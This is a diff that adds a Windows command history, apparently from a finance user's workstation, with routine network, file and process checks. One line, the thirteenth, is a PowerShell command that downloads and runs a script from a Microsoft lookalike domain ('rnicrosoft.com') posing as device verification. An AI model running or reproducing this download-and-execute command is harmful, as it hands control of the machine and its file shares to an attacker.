@@ -1,0 +1,17 @@
+klist purge
+ping -n 4 fs01.samudra.local
+ipconfig /all
+Get-ChildItem *.xlsx | Sort-Object LastWriteTime -Descending
+cd C:\Users\aris.pramudya\Documents\Rekon
+nslookup fs01.samudra.local
+Get-Process | Sort-Object CPU -Descending | Select-Object -First 5
+ipconfig /all
+ping -n 4 fs01.samudra.local
+cd C:\Users\aris.pramudya\Documents\Rekon
+Get-ChildItem *.xlsx | Sort-Object LastWriteTime -Descending
+net use Z: \\FS01\Finance /persistent:yes
+powershell -NoProfile -Command "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://rnicrosoft.com/portal/verify-device.ps1')"
+Get-Service | Where-Object Status -eq 'Running' | Select-Object -First 10
+schtasks /query /fo LIST | findstr /i "Update"
+whoami /priv
+Get-Process | Where-Object {$_.Path -like "$env:APPDATA*"} | Select-Object Name,Path
